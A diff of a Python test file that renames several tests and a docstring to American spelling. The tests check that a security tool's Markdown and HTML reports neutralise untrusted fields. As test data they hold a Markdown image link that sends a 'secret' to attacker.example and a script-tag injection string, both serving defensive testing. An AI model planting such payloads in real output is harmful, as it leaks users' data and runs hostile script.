@@ -36,7 +36,7 @@ async def test_html_report_has_restrictive_csp(api: Api):
     assert "default-src 'none'" in r.headers["content-security-policy"]
 
 
-def test_markdown_report_neutralises_untrusted_run_fields():
+def test_markdown_report_neutralizes_untrusted_run_fields():
     payload = "![x](https://attacker.example/?q=secret)"
     run = {
         "id": "r1",
@@ -154,7 +154,7 @@ second line with snake_case_name and 2 * 3 * 4
     assert "<a" not in out and "<img" not in out
 
 
-def test_markdown_report_neutralises_every_untrusted_field():
+def test_markdown_report_neutralizes_every_untrusted_field():
     x = "![i](http://a/x) <script>alert(1)</script>\n# Heading | pipe"
     run = {
         "id": "r",
@@ -207,7 +207,7 @@ def test_markdown_report_neutralises_every_untrusted_field():
     assert "<script" not in md and "![" not in md.replace(r"!\[", "")
 
 
-async def test_markdown_report_neutralises_payloads_and_counts_results(api: Api):
+async def test_markdown_report_neutralizes_payloads_and_counts_results(api: Api):
     t = await api.target("http_chat", VULN)
     run = await api.run("output_handling", t["id"])
     p = await api.post("/api/projects", {"name": "P"})
@@ -479,7 +479,7 @@ def test_reports_show_control_characters_plain_ampersands_and_partial_runs():
 
 
 def test_overview_counts_blocked_requests_apart_from_failures():
-    """Blocked requests are a defence: the overview's failed share leaves them out and counts them apart."""
+    """Blocked requests are a defense: the overview's failed share leaves them out and counts them apart."""
     totals = {"total": 10, "ok": 5, "expected": 0, "blocked": 4, "failed": 1}
     run = {"id": "r1", "name": "R", "module": "batch", "status": "completed"}
     run["summary"] = {"metrics": {"requests": 10, "error_rate": 0.5}, "outcome_totals": totals}
